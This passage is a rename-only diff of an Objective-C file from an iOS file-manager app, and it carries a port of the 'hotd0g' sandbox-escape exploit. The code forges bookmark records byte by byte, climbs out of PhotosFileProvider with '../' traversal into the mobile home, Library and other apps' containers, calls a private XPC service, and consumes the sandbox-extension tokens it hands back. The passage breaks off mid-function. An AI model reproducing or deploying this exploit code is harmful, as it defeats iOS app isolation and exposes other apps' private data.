@@ -1,17 +1,17 @@
 //
-//  WQHotdog.m
-//  WQ Files
+//  HDHotdog.m
+//  HD Files
 //
 //  hotd0g by Simon Münch (lostfnm), https://github.com/lostfnm/hotd0g,
-//  GPL-3.0-or-later. See WQHotdog.h for what the bug is.
+//  GPL-3.0-or-later. See HDHotdog.h for what the bug is.
 //
-//  Ported from the public proof of concept, trimmed to the capability WQ
+//  Ported from the public proof of concept, trimmed to the capability HD
 //  Files needs: turn a path into a consumed sandbox-extension handle, and
 //  list a folder after granting it. The bookmark surgery (the hard,
 //  byte-exact part) is kept faithfully.
 //
 //  Enhancements over the first port, adapted from iOSVNNews/M7C10
-//  (WQHotd0gBridge.m, GPL-3.0-or-later) and rooootdev/blobswap:
+//  (HDHotd0gBridge.m, GPL-3.0-or-later) and rooootdev/blobswap:
 //    - the PhotosFileProvider traversal also reaches /private/var/mobile and
 //      /private/var/mobile/Library, so Library paths no longer depend on the
 //      slow LocalStorage inode walk;
@@ -19,7 +19,7 @@
 //      missing-entitlement hint (com.apple.developer.siri, XPC 4097);
 //    - carrier discovery accepts the Mobile Documents bookmark itself, a
 //      shared "File Provider Storage" folder, and the saved picker result;
-//    - wq_hotdog_list_dir lets the container parents be listed directly,
+//    - hd_list_dir lets the container parents be listed directly,
 //      which replaces the multi-hour inode scan on iOS 18.
 //
 //  worse_query stays the primary route where it works; hotd0g is used when
@@ -27,8 +27,8 @@
 //  or first when the user selects Prefer hotd0g.
 //
 
-#import "WQHotdog.h"
-#import "WQAccess.h"           // wq_log
+#import "HDHotdog.h"
+#import "HDAccess.h"           // hd_log
 #import <TargetConditionals.h>
 #import <dlfcn.h>
 #import <dirent.h>
@@ -45,7 +45,7 @@
 
 // The daemon's reply carries three arguments. A bare (id) reply block yields a
 // misleading INTERRUPTED error, so the signature must match exactly.
-@protocol WQHDVoiceShortcuts <NSObject>
+@protocol HDVoiceShortcuts <NSObject>
 - (void)getVoiceShortcutsWithCompletion:(void (^)(NSArray *shortcuts, NSError *error))completion;
 - (void)resolveBookmarkData:(NSData *)data
                  completion:(void (^)(FPSandboxingURLWrapper *wrapper, NSData *bookmark, NSError *error))completion;
@@ -55,7 +55,7 @@
 // though the class and its machinery are present. Calling them through this
 // locally-declared protocol (which carries no availability) compiles and runs,
 // the way the original reaches them dynamically.
-@protocol WQHDXPCConnection <NSObject>
+@protocol HDXPCConnection <NSObject>
 - (instancetype)initWithMachServiceName:(NSString *)name options:(NSUInteger)options;
 @property (readwrite, retain) NSXPCInterface *remoteObjectInterface;
 - (void)setInterruptionHandler:(void (^)(void))handler;
@@ -65,7 +65,7 @@
 - (void)invalidate;
 @end
 
-@protocol WQHDXPCInterface <NSObject>
+@protocol HDXPCInterface <NSObject>
 + (id)interfaceWithProtocol:(Protocol *)protocol;
 - (void)setClasses:(NSSet<Class> *)classes forSelector:(SEL)sel argumentIndex:(NSUInteger)arg ofReply:(BOOL)ofReply;
 - (NSSet<Class> *)classesForSelector:(SEL)sel argumentIndex:(NSUInteger)arg ofReply:(BOOL)ofReply;
@@ -73,7 +73,7 @@
 
 #pragma mark - state
 
-static NSRecursiveLock *wq_hd_lock(void)
+static NSRecursiveLock *hd_lock(void)
 {
     static NSRecursiveLock *lock;
     static dispatch_once_t once;
@@ -85,10 +85,10 @@ static NSString *gHDStatus = @"not probed yet";
 static CFAbsoluteTime gHDLastConnectFailure;
 static CFAbsoluteTime gHDLastCarrierAttempt;
 static BOOL gHDConnected;
-// The service answered the connection test (resolving a bookmark to WQ Files'
+// The service answered the connection test (resolving a bookmark to HD Files'
 // own temp folder) with EPERM. Seen on iOS 15.8.8 after many grants across
 // launches: it then refuses everything until it is restarted (a device
-// restart does that); a fresh WQ Files launch doesn't help.
+// restart does that); a fresh HD Files launch doesn't help.
 static BOOL gHDServiceRefused;
 static BOOL gHDCarrierSearched;
 static NSData *gCarrierBM;
@@ -98,26 +98,26 @@ static NSMutableDictionary<NSString *, NSNumber *> *gHDFailedPaths;
 // A short negative cache: a folder that just failed is retried after a few
 // seconds (a picker result, a cold daemon). It must not retry 200 containers
 // per scan while the signature or carrier is broken.
-static const NSTimeInterval kWQHDFailureRetry __attribute__((unused)) = 6.0;
-static const NSTimeInterval kWQHDConnectRetry __attribute__((unused)) = 5.0;
+static const NSTimeInterval kHDFailureRetry __attribute__((unused)) = 6.0;
+static const NSTimeInterval kHDConnectRetry __attribute__((unused)) = 5.0;
 // The automatic carrier search (bookmarks of several folders and one XPC
 // call) finds nothing on a device without iCloud Drive, however often it is
 // asked. The folder retry above made it run every few seconds of activity.
-static const NSTimeInterval kWQHDCarrierSearchRetry __attribute__((unused)) = 300.0;
+static const NSTimeInterval kHDCarrierSearchRetry __attribute__((unused)) = 300.0;
 
 #if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
-static void wq_hd_set_status(NSString *status)
+static void hd_set_status(NSString *status)
 {
-    NSRecursiveLock *lock = wq_hd_lock();
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
     gHDStatus = [status copy] ?: @"unknown";
     [lock unlock];
 }
 #endif
 
-NSString *wq_hotdog_status(void)
+NSString *hd_status(void)
 {
-    NSRecursiveLock *lock = wq_hd_lock();
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
     NSString *status = [gHDStatus copy] ?: @"unknown";
     [lock unlock];
@@ -125,19 +125,19 @@ NSString *wq_hotdog_status(void)
 }
 
 #if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
-static BOOL wq_hd_path_recently_failed(NSString *path)
+static BOOL hd_path_recently_failed(NSString *path)
 {
-    NSRecursiveLock *lock = wq_hd_lock();
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
     NSNumber *at = gHDFailedPaths[path];
-    BOOL recent = at && CFAbsoluteTimeGetCurrent() - at.doubleValue < kWQHDFailureRetry;
+    BOOL recent = at && CFAbsoluteTimeGetCurrent() - at.doubleValue < kHDFailureRetry;
     [lock unlock];
     return recent;
 }
 
-static void wq_hd_note_failure(NSString *path)
+static void hd_note_failure(NSString *path)
 {
-    NSRecursiveLock *lock = wq_hd_lock();
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
     if (!gHDFailedPaths) gHDFailedPaths = [NSMutableDictionary new];
     if (gHDFailedPaths.count > 2048) [gHDFailedPaths removeAllObjects];
@@ -147,9 +147,9 @@ static void wq_hd_note_failure(NSString *path)
 
 #endif
 
-static void wq_hd_clear_failures(void)
+static void hd_clear_failures(void)
 {
-    NSRecursiveLock *lock = wq_hd_lock();
+    NSRecursiveLock *lock = hd_lock();
     [lock lock];
     [gHDFailedPaths removeAllObjects];
     gHDLastConnectFailure = 0;
@@ -160,7 +160,7 @@ static void wq_hd_clear_failures(void)
 #pragma mark - sandbox extension primitives (resolved like worse_query does)
 
 #if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
-static int64_t wq_hd_consume(const char *token)
+static int64_t hd_consume(const char *token)
 {
     typedef int64_t (*consume_fn)(const char *);
     static consume_fn consume;
@@ -169,7 +169,7 @@ static int64_t wq_hd_consume(const char *token)
     return consume ? consume(token) : -1;
 }
 
-static void wq_hd_release(int64_t handle)
+static void hd_release(int64_t handle)
 {
     typedef int (*release_fn)(int64_t);
     static release_fn release;
@@ -179,11 +179,11 @@ static void wq_hd_release(int64_t handle)
 }
 
 // The extra extensions a reply carries were consumed and never released.
-// The kernel limits how many extensions a process holds, and WQAccess keeps
+// The kernel limits how many extensions a process holds, and HDAccess keeps
 // its own grants under that (192); these weren't counted, so with them on
 // every reply (iOS 15.8.8) grants started failing after a few hundred
 // folders. Keep the most recent ones and release the oldest.
-static void wq_hd_hold_extra(int64_t handle, NSString *kind)
+static void hd_hold_extra(int64_t handle, NSString *kind)
 {
     if (handle < 0) return;
     static NSMutableArray<NSNumber *> *held;
@@ -192,21 +192,21 @@ static void wq_hd_hold_extra(int64_t handle, NSString *kind)
     static dispatch_once_t once;
     dispatch_once(&once, ^{ held = [NSMutableArray new]; lock = [NSLock new]; });
     [lock lock];
-    if (seen++ == 0) wq_log(@"hotdog: replies carry an extra %@ extension; keeping at most 32 of them", kind);
+    if (seen++ == 0) hd_log(@"hotdog: replies carry an extra %@ extension; keeping at most 32 of them", kind);
     [held addObject:@(handle)];
     NSMutableArray<NSNumber *> *old = [NSMutableArray new];
     while (held.count > 32) { [old addObject:held.firstObject]; [held removeObjectAtIndex:0]; }
     [lock unlock];
-    for (NSNumber *h in old) wq_hd_release(h.longLongValue);
+    for (NSNumber *h in old) hd_release(h.longLongValue);
 }
 
-static int64_t wq_hd_consume_scope(NSData *scope)
+static int64_t hd_consume_scope(NSData *scope)
 {
     if (!scope.length) return -1;
     NSMutableData *z = [scope mutableCopy];
     char nul = 0;
     [z appendBytes:&nul length:1];
-    return wq_hd_consume((const char *)z.bytes);
+    return hd_consume((const char *)z.bytes);
 }
 
 #endif
@@ -215,7 +215,7 @@ static int64_t wq_hd_consume_scope(NSData *scope)
 // A path is usable after a token when it can be opened or listed. The daemon
 // may answer with a parent (a "../" traversal), so compare by trying the
 // request, not by trusting the reply's URL spelling.
-static BOOL wq_hd_openable(NSString *path)
+static BOOL hd_openable(NSString *path)
 {
     const char *p = path.fileSystemRepresentation;
     if (!p) return NO;
@@ -236,41 +236,41 @@ static NSString *const kMobileRoot = @"/private/var/mobile";
 static NSString *const kPhotosProvider = @"com.apple.mobileslideshow.PhotosFileProvider";
 static NSString *const kLocalStorageProvider = @"com.apple.FileProvider.LocalStorage";
 
-static NSString *wq_hd_norm(NSString *path)
+static NSString *hd_norm(NSString *path)
 {
     // Standardize first, then add /private. On some releases
     // -stringByStandardizingPath returns the /var/... spelling; prefixing first
     // would then leave "/private/var/..." as "/var/..." (or vice versa), and
-    // every supported-path test would fail silently. WQAccess's wq_norm uses
+    // every supported-path test would fail silently. HDAccess's hd_norm uses
     // the same order for the same reason.
     NSString *p = (path ?: @"").stringByStandardizingPath;
     if ([p hasPrefix:@"/var/"]) p = [@"/private" stringByAppendingString:p];
     return p;
 }
 
-static BOOL wq_hd_under(NSString *path, NSString *root)
+static BOOL hd_under(NSString *path, NSString *root)
 {
     return [path isEqualToString:root] || [path hasPrefix:[root stringByAppendingString:@"/"]];
 }
 
-BOOL wq_hotdog_supports(NSString *path)
+BOOL hd_supports(NSString *path)
 {
-    NSString *canonical = wq_hd_norm(path);
+    NSString *canonical = hd_norm(path);
     BOOL supported = [canonical isEqualToString:kMobileRoot] ||
-                     wq_hd_under(canonical, kContainersRoot) ||
-                     wq_hd_under(canonical, kMediaRoot) ||
-                     wq_hd_under(canonical, kLibraryRoot);
+                     hd_under(canonical, kContainersRoot) ||
+                     hd_under(canonical, kMediaRoot) ||
+                     hd_under(canonical, kLibraryRoot);
     // A path under mobile that normalization turned into an unsupported
     // spelling is exactly the bug that made hotd0g skip silently on iOS 18.
     if (!supported && ([canonical hasPrefix:@"/private/var/mobile"] || [canonical hasPrefix:@"/var/mobile"]))
-        wq_log(@"hotdog: %@ (canonical %@) is outside the reachable roots", path, canonical);
+        hd_log(@"hotdog: %@ (canonical %@) is outside the reachable roots", path, canonical);
     return supported;
 }
 
 // PhotosFileProvider's own tree sits four levels under Containers. Climbing
 // out with "../" reaches Containers (4), the mobile home (5), Media (5, then
 // into Media) and Library (5, then into Library).
-static __attribute__((unused)) NSString *wq_hd_photos_item(NSString *canonical)
+static __attribute__((unused)) NSString *hd_photos_item(NSString *canonical)
 {
     if ([canonical isEqualToString:kMobileRoot]) return @"../../../../..";
     if ([canonical isEqualToString:kMediaRoot]) return @"../../../../../Media";
@@ -288,7 +288,7 @@ static __attribute__((unused)) NSString *wq_hd_photos_item(NSString *canonical)
 // Directory children as full paths. Kept separate so the host fixtures can
 // check that a listing is never returned as bare names (the bug that made
 // every app-container grant fail with "no token" on iOS 18.5).
-static __attribute__((unused)) NSArray<NSString *> *wq_hd_child_paths(NSString *dir, NSArray<NSString *> *names)
+static __attribute__((unused)) NSArray<NSString *> *hd_child_paths(NSString *dir, NSArray<NSString *> *names)
 {
     NSMutableArray<NSString *> *children = [NSMutableArray arrayWithCapacity:names.count];
     for (NSString *name in names) {
@@ -306,7 +306,7 @@ static __attribute__((unused)) NSArray<NSString *> *wq_hd_child_paths(NSString *
 // record (the FileProvider identifier, key 0x2070) and rebuild the blob with
 // that one record replaced, preserving every other record and the TOC chain.
 
-static uint32_t wq_bm_read32(NSData *d, NSUInteger off, BOOL *ok)
+static uint32_t hd_bm_read32(NSData *d, NSUInteger off, BOOL *ok)
 {
     if (off + 4 > d.length) { *ok = NO; return 0; }
     uint32_t v = 0;
@@ -315,20 +315,20 @@ static uint32_t wq_bm_read32(NSData *d, NSUInteger off, BOOL *ok)
 }
 
 // Record offset for a TOC key, or UINT32_MAX. Walks the whole TOC chain.
-static uint32_t wq_bm_key_offset(NSData *bm, NSUInteger hdr, uint32_t key)
+static uint32_t hd_bm_key_offset(NSData *bm, NSUInteger hdr, uint32_t key)
 {
     BOOL ok = YES;
-    uint32_t tocOff = wq_bm_read32(bm, hdr, &ok);
+    uint32_t tocOff = hd_bm_read32(bm, hdr, &ok);
     int guard = 0;
     while (tocOff && ok && guard++ < 8) {
         NSUInteger t = hdr + tocOff;
-        uint32_t next = wq_bm_read32(bm, t + 12, &ok);
-        uint32_t count = wq_bm_read32(bm, t + 16, &ok);
+        uint32_t next = hd_bm_read32(bm, t + 12, &ok);
+        uint32_t count = hd_bm_read32(bm, t + 16, &ok);
         if (!ok || count > 256) break;
         for (uint32_t i = 0; i < count; i++) {
             NSUInteger e = t + 20 + i * 12;
-            uint32_t k = wq_bm_read32(bm, e, &ok);
-            uint32_t o = wq_bm_read32(bm, e + 4, &ok);
+            uint32_t k = hd_bm_read32(bm, e, &ok);
+            uint32_t o = hd_bm_read32(bm, e + 4, &ok);
             if (!ok) break;
             if (k == key) return o;
         }
@@ -338,7 +338,7 @@ static uint32_t wq_bm_key_offset(NSData *bm, NSUInteger hdr, uint32_t key)
 }
 
 // Appends one record, 4-byte aligned, and returns its new offset (from hdr).
-static uint32_t wq_bm_append(NSMutableData *body, uint32_t type, const void *data, uint32_t len)
+static uint32_t hd_bm_append(NSMutableData *body, uint32_t type, const void *data, uint32_t len)
 {
     while (body.length % 4) { uint8_t z = 0; [body appendBytes:&z length:1]; }
     uint32_t off = (uint32_t)body.length;
@@ -352,29 +352,29 @@ static uint32_t wq_bm_append(NSMutableData *body, uint32_t type, const void *dat
 
 // Re-emits the record at oldOff into body, following array records (0x0601)
 // which hold child offsets, and substituting the one leaf we are replacing.
-static uint32_t wq_bm_emit(NSData *src, NSUInteger hdr, uint32_t oldOff,
+static uint32_t hd_bm_emit(NSData *src, NSUInteger hdr, uint32_t oldOff,
                            NSMutableData *body, NSMutableDictionary *memo,
                            uint32_t leafOldOff, NSData *leaf, uint32_t leafType, BOOL *bad)
 {
     if (*bad) return 0;
     if (oldOff == leafOldOff && leaf)
-        return wq_bm_append(body, leafType, leaf.bytes, (uint32_t)leaf.length);
+        return hd_bm_append(body, leafType, leaf.bytes, (uint32_t)leaf.length);
     NSNumber *seen = memo[@(oldOff)];
     if (seen) return seen.unsignedIntValue;
 
     BOOL ok = YES;
     NSUInteger base = hdr + oldOff;
-    uint32_t len = wq_bm_read32(src, base, &ok);
-    uint32_t type = wq_bm_read32(src, base + 4, &ok);
+    uint32_t len = hd_bm_read32(src, base, &ok);
+    uint32_t type = hd_bm_read32(src, base + 4, &ok);
     if (!ok || base + 8 + len > src.length) { *bad = YES; return 0; }
 
     uint32_t newOff;
     if (type == 0x0601) {
         NSMutableArray *children = [NSMutableArray array];
         for (uint32_t i = 0; i + 4 <= len; i += 4) {
-            uint32_t c = wq_bm_read32(src, base + 8 + i, &ok);
+            uint32_t c = hd_bm_read32(src, base + 8 + i, &ok);
             if (!ok) { *bad = YES; return 0; }
-            [children addObject:@(wq_bm_emit(src, hdr, c, body, memo, leafOldOff, leaf, leafType, bad))];
+            [children addObject:@(hd_bm_emit(src, hdr, c, body, memo, leafOldOff, leaf, leafType, bad))];
             if (*bad) return 0;
         }
         NSMutableData *offs = [NSMutableData data];
@@ -382,49 +382,49 @@ static uint32_t wq_bm_emit(NSData *src, NSUInteger hdr, uint32_t oldOff,
             uint32_t v = OSSwapHostToLittleInt32(n.unsignedIntValue);
             [offs appendBytes:&v length:4];
         }
-        newOff = wq_bm_append(body, 0x0601, offs.bytes, (uint32_t)offs.length);
+        newOff = hd_bm_append(body, 0x0601, offs.bytes, (uint32_t)offs.length);
     } else {
-        newOff = wq_bm_append(body, type, (const uint8_t *)src.bytes + base + 8, len);
+        newOff = hd_bm_append(body, type, (const uint8_t *)src.bytes + base + 8, len);
     }
     memo[@(oldOff)] = @(newOff);
     return newOff;
 }
 
 // Raw bytes of the record a TOC key points at. Nil when the key is absent.
-static NSData *wq_bm_record(NSData *bm, uint32_t key)
+static NSData *hd_bm_record(NSData *bm, uint32_t key)
 {
     BOOL ok = YES;
-    uint32_t hdr = wq_bm_read32(bm, 12, &ok);
+    uint32_t hdr = hd_bm_read32(bm, 12, &ok);
     if (!ok) return nil;
-    uint32_t off = wq_bm_key_offset(bm, hdr, key);
+    uint32_t off = hd_bm_key_offset(bm, hdr, key);
     if (off == UINT32_MAX) return nil;
     NSUInteger base = hdr + off;
-    uint32_t len = wq_bm_read32(bm, base, &ok);
+    uint32_t len = hd_bm_read32(bm, base, &ok);
     if (!ok || base + 8 + len > bm.length) return nil;
     return [bm subdataWithRange:NSMakeRange(base + 8, len)];
 }
 
 // Full rebuild replacing ONE TOC key's record wholesale (new bytes and type).
-static __attribute__((unused)) NSData *wq_bm_rebuild(NSData *src, uint32_t key, NSData *newRec, uint32_t newType)
+static __attribute__((unused)) NSData *hd_bm_rebuild(NSData *src, uint32_t key, NSData *newRec, uint32_t newType)
 {
     BOOL ok = YES;
-    uint32_t hdr = wq_bm_read32(src, 12, &ok);
+    uint32_t hdr = hd_bm_read32(src, 12, &ok);
     if (!ok || hdr < 16 || hdr > src.length) return nil;
-    uint32_t targetOff = wq_bm_key_offset(src, hdr, key);
+    uint32_t targetOff = hd_bm_key_offset(src, hdr, key);
     if (targetOff == UINT32_MAX) return nil;   // we only replace an existing key
 
     NSMutableArray *tocIDs = [NSMutableArray array], *tocEntries = [NSMutableArray array];
-    uint32_t tocOff = wq_bm_read32(src, hdr, &ok);
+    uint32_t tocOff = hd_bm_read32(src, hdr, &ok);
     int guard = 0;
     while (tocOff && ok && guard++ < 8) {
         NSUInteger t = hdr + tocOff;
-        uint32_t tid = wq_bm_read32(src, t + 8, &ok), next = wq_bm_read32(src, t + 12, &ok);
-        uint32_t count = wq_bm_read32(src, t + 16, &ok);
+        uint32_t tid = hd_bm_read32(src, t + 8, &ok), next = hd_bm_read32(src, t + 12, &ok);
+        uint32_t count = hd_bm_read32(src, t + 16, &ok);
         if (!ok || count > 256) return nil;
         NSMutableArray *ents = [NSMutableArray array];
         for (uint32_t i = 0; i < count; i++) {
             NSUInteger e = t + 20 + i * 12;
-            uint32_t k = wq_bm_read32(src, e, &ok), o = wq_bm_read32(src, e + 4, &ok);
+            uint32_t k = hd_bm_read32(src, e, &ok), o = hd_bm_read32(src, e + 4, &ok);
             if (!ok) return nil;
             [ents addObject:@[@(k), @(o)]];
         }
@@ -444,7 +444,7 @@ static __attribute__((unused)) NSData *wq_bm_rebuild(NSData *src, uint32_t key, 
         NSMutableArray *ne = [NSMutableArray array];
         for (NSArray *kv in ents) {
             uint32_t o = [kv[1] unsignedIntValue];
-            uint32_t n = wq_bm_emit(src, hdr, o, body, memo, targetOff, newRec, newType, &bad);
+            uint32_t n = hd_bm_emit(src, hdr, o, body, memo, targetOff, newRec, newType, &bad);
             if (bad) return nil;
             [ne addObject:@[kv[0], @(n)]];
         }
@@ -489,11 +489,11 @@ static __attribute__((unused)) NSData *wq_bm_rebuild(NSData *src, uint32_t key, 
 // The vulnerable resolve path does not recheck it against the replacement
 // provider/domain/item, so a bookmark from LocalStorage ("On My iPhone") is
 // just as usable as one from CloudDocs.
-static NSString *const kWQHotdogCarrierPref = @"WQHotdogCarrierBookmark.v1";
+static NSString *const kHDHotdogCarrierPref = @"HDHotdogCarrierBookmark.v1";
 
 // The blob is base64 and may itself contain "/", so split at the provider
 // ("/com.") instead of taking the second "/"-separated component.
-static BOOL wq_hd_parse_fp_blob(NSString *fpid, NSString **outBlob)
+static BOOL hd_parse_fp_blob(NSString *fpid, NSString **outBlob)
 {
     if (![fpid isKindOfClass:NSString.class] || ![fpid hasPrefix:@"fp:/"]) return NO;
     NSRange provider = [fpid rangeOfString:@"/com." options:0 range:NSMakeRange(4, fpid.length - 4)];
@@ -510,19 +510,19 @@ static BOOL wq_hd_parse_fp_blob(NSString *fpid, NSString **outBlob)
 }
 
 // Validate and split a bookmark's FileProvider identifier (key 0x2070).
-static BOOL wq_hd_carrier_from_bookmark(NSData *b, NSData **outBM, NSString **outBlob)
+static BOOL hd_carrier_from_bookmark(NSData *b, NSData **outBM, NSString **outBlob)
 {
     if (!b.length) return NO;
-    NSData *rec = wq_bm_record(b, 0x2070);
+    NSData *rec = hd_bm_record(b, 0x2070);
     NSString *fpid = rec ? [[NSString alloc] initWithData:rec encoding:NSUTF8StringEncoding] : nil;
     NSString *blob = nil;
-    if (!wq_hd_parse_fp_blob(fpid, &blob)) return NO;
+    if (!hd_parse_fp_blob(fpid, &blob)) return NO;
     if (outBM) *outBM = b;
     if (outBlob) *outBlob = blob;
     return YES;
 }
 
-static BOOL wq_hd_bookmark_for(NSString *path, NSData **outBM, NSError **outError)
+static BOOL hd_bookmark_for(NSString *path, NSData **outBM, NSError **outError)
 {
     NSError *e = nil;
     NSData *bm = [[NSURL fileURLWithPath:path] bookmarkDataWithOptions:0
@@ -536,47 +536,47 @@ static BOOL wq_hd_bookmark_for(NSString *path, NSData **outBM, NSError **outErro
 
 // Bookmark a URL and lift the opaque blob from its FileProvider identifier.
 // `label` names the source in the Log without exposing the blob itself.
-static BOOL wq_hd_carrier_from_url(NSURL *url, NSString *label, NSData **outBM, NSString **outBlob)
+static BOOL hd_carrier_from_url(NSURL *url, NSString *label, NSData **outBM, NSString **outBlob)
 {
     BOOL scoped = [url startAccessingSecurityScopedResource];
     NSData *b = nil;
     NSError *e = nil;
-    BOOL made = wq_hd_bookmark_for(url.path, &b, &e);
+    BOOL made = hd_bookmark_for(url.path, &b, &e);
     if (scoped) [url stopAccessingSecurityScopedResource];
     if (!made) {
-        wq_log(@"hotdog: carrier %@: bookmark failed (%@ %ld)", label, e.domain, (long)e.code);
+        hd_log(@"hotdog: carrier %@: bookmark failed (%@ %ld)", label, e.domain, (long)e.code);
         return NO;
     }
-    if (!wq_hd_carrier_from_bookmark(b, outBM, outBlob)) {
-        wq_log(@"hotdog: carrier %@: bookmark has no FileProvider identifier", label);
+    if (!hd_carrier_from_bookmark(b, outBM, outBlob)) {
+        hd_log(@"hotdog: carrier %@: bookmark has no FileProvider identifier", label);
         return NO;
     }
-    wq_log(@"hotdog: carrier from %@", label);
+    hd_log(@"hotdog: carrier from %@", label);
     return YES;
 }
 
 #if TARGET_OS_IPHONE && !TARGET_OS_SIMULATOR
-static BOOL wq_hd_resolve_bookmark(NSData *bm, NSString **outURL, NSData **outScope,
+static BOOL hd_resolve_bookmark(NSData *bm, NSString **outURL, NSData **outScope,
                                    NSTimeInterval timeout, NSString **outError);
 
 // Try one candidate path as a carrier.
-static BOOL wq_hd_carrier_from(NSString *path, NSData **outBM, NSString **outBlob)
+static BOOL hd_carrier_from(NSString *path, NSData **outBM, NSString **outBlob)
 {
     struct stat st;
     if (lstat(path.fileSystemRepresentation, &st) != 0) {
-        wq_log(@"hotdog: carrier %@: not present (errno %d)", path.lastPathComponent, errno);
+        hd_log(@"hotdog: carrier %@: not present (errno %d)", path.lastPathComponent, errno);
         return NO;
     }
-    return wq_hd_carrier_from_url([NSURL fileURLWithPath:path], path.lastPathComponent, outBM, outBlob);
+    return hd_carrier_from_url([NSURL fileURLWithPath:path], path.lastPathComponent, outBM, outBlob);
 }
 
 // Scan a folder for any real FileProvider bookmark (the folder itself or one
 // of up to 16 children, depth-first). Used for "Mobile Documents" providers
 // and for a shared "File Provider Storage" folder.
-static BOOL wq_hd_scan_carrier_dir(NSString *dir, NSUInteger depth, NSData **outBM, NSString **outBlob)
+static BOOL hd_scan_carrier_dir(NSString *dir, NSUInteger depth, NSData **outBM, NSString **outBlob)
 {
     NSData *b = nil;
-    if (wq_hd_bookmark_for(dir, &b, NULL) && wq_hd_carrier_from_bookmark(b, outBM, outBlob)) return YES;
+    if (hd_bookmark_for(dir, &b, NULL) && hd_carrier_from_bookmark(b, outBM, outBlob)) return YES;
     if (depth == 0) return NO;
     NSArray<NSString *> *entries = [NSFileManager.defaultManager contentsOfDirectoryAtPath:dir error:NULL];
     if (!entries) return NO;
@@ -584,14 +584,14 @@ static BOOL wq_hd_scan_carrier_dir(NSString *dir, NSUInteger depth, NSData **out
     for (NSString *entry in [entries sortedArrayUsingSelector:@selector(compare:)]) {
         if ([entry hasPrefix:@"."]) continue;
         NSString *child = [dir stringByAppendingPathComponent:entry];
-        if (wq_hd_bookmark_for(child, &b, NULL) && wq_hd_carrier_from_bookmark(b, outBM, outBlob)) return YES;
-        if (depth > 1 && wq_hd_scan_carrier_dir(child, depth - 1, outBM, outBlob)) return YES;
+        if (hd_bookmark_for(child, &b, NULL) && hd_carrier_from_bookmark(b, outBM, outBlob)) return YES;
+        if (depth > 1 && hd_scan_carrier_dir(child, depth - 1, outBM, outBlob)) return YES;
         if (++checked >= 16) break;
     }
     return NO;
 }
 
-static NSArray<NSString *> *wq_hd_mobile_document_candidates(void)
+static NSArray<NSString *> *hd_mobile_document_candidates(void)
 {
     NSMutableArray *out = [NSMutableArray array];
     NSString *docs = [kLibraryRoot stringByAppendingPathComponent:@"Mobile Documents"];
@@ -609,7 +609,7 @@ static NSArray<NSString *> *wq_hd_mobile_document_candidates(void)
 // iPhone" provider. The AppGroup parent is normally denied; when a grant from
 // worse_query is around (iOS 26/27), this can still find a carrier without the
 // picker. It is only a convenience: the picker below is the reliable route.
-static BOOL wq_hd_file_provider_storage_carrier(NSData **outBM, NSString **outBlob)
+static BOOL hd_file_provider_storage_carrier(NSData **outBM, NSString **outBlob)
 {
     NSString *root = @"/private/var/mobile/Containers/Shared/AppGroup";
     NSArray<NSString *> *children = [NSFileManager.defaultManager contentsOfDirectoryAtPath:root error:NULL];
@@ -618,8 +618,8 @@ static BOOL wq_hd_file_provider_storage_carrier(NSData **outBM, NSString **outBl
                              stringByAppendingPathComponent:@"File Provider Storage"];
         struct stat st;
         if (lstat(storage.fileSystemRepresentation, &st) != 0 || !S_ISDIR(st.st_mode)) continue;
-        if (wq_hd_scan_carrier_dir(storage, 2, outBM, outBlob)) {
-            wq_log(@"hotdog: carrier from File Provider Storage (%@)", child);
+        if (hd_scan_carrier_dir(storage, 2, outBM, outBlob)) {
+            hd_log(@"hotdog: carrier from File Provider Storage (%@)", child);
             return YES;
         }
     }
@@ -630,74 +630,74 @@ static BOOL wq_hd_file_provider_storage_carrier(NSData **outBM, NSString **outBl
 // bookmark is itself a FileProvider bookmark; otherwise resolving it gives
 // temporary access so CloudDocs and the other provider folders can be
 // bookmarked. Every step is logged, so one device run shows what exists.
-static BOOL wq_hd_find_automatic_carrier(NSData **outBM, NSString **outBlob)
+static BOOL hd_find_automatic_carrier(NSData **outBM, NSString **outBlob)
 {
-    // WQ Files' own Documents folder is shared in Files (On My iPhone →
-    // WQ Files: UIFileSharingEnabled), so it may belong to the LocalStorage
+    // HD Files' own Documents folder is shared in Files (On My iPhone →
+    // HD Files: UIFileSharingEnabled), so it may belong to the LocalStorage
     // domain and its bookmark carry a FileProvider identifier. Needs no
     // access to anything else; logged either way.
     NSString *ownDocs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-    if (ownDocs.length && wq_hd_carrier_from(ownDocs, outBM, outBlob)) {
-        wq_log(@"hotdog: carrier is WQ Files' own Documents folder");
+    if (ownDocs.length && hd_carrier_from(ownDocs, outBM, outBlob)) {
+        hd_log(@"hotdog: carrier is HD Files' own Documents folder");
         return YES;
     }
 
     NSString *docs = [kLibraryRoot stringByAppendingPathComponent:@"Mobile Documents"];
     NSData *docsBM = nil;
     NSError *docsError = nil;
-    if (wq_hd_bookmark_for(docs, &docsBM, &docsError) && docsBM.length) {
-        if (wq_hd_carrier_from_bookmark(docsBM, outBM, outBlob)) {
-            wq_log(@"hotdog: carrier is the Mobile Documents bookmark");
+    if (hd_bookmark_for(docs, &docsBM, &docsError) && docsBM.length) {
+        if (hd_carrier_from_bookmark(docsBM, outBM, outBlob)) {
+            hd_log(@"hotdog: carrier is the Mobile Documents bookmark");
             return YES;
         }
         // Access to the folder first, or a denied parent looks like a missing
         // CloudDocs directory when its bookmark is made below.
         NSData *scope = nil;
         NSString *error = nil;
-        if (wq_hd_resolve_bookmark(docsBM, NULL, &scope, 4.0, &error) && scope.length) {
+        if (hd_resolve_bookmark(docsBM, NULL, &scope, 4.0, &error) && scope.length) {
             // Held like the other extra extensions, so the oldest are
             // released: consumed and dropped, each search leaked one.
-            wq_hd_hold_extra(wq_hd_consume_scope(scope), @"Mobile Documents bootstrap");
-            wq_log(@"hotdog: Mobile Documents bootstrap granted");
+            hd_hold_extra(hd_consume_scope(scope), @"Mobile Documents bootstrap");
+            hd_log(@"hotdog: Mobile Documents bootstrap granted");
         } else {
-            wq_log(@"hotdog: Mobile Documents bootstrap failed (%@)", error ?: @"no token");
+            hd_log(@"hotdog: Mobile Documents bootstrap failed (%@)", error ?: @"no token");
         }
     } else {
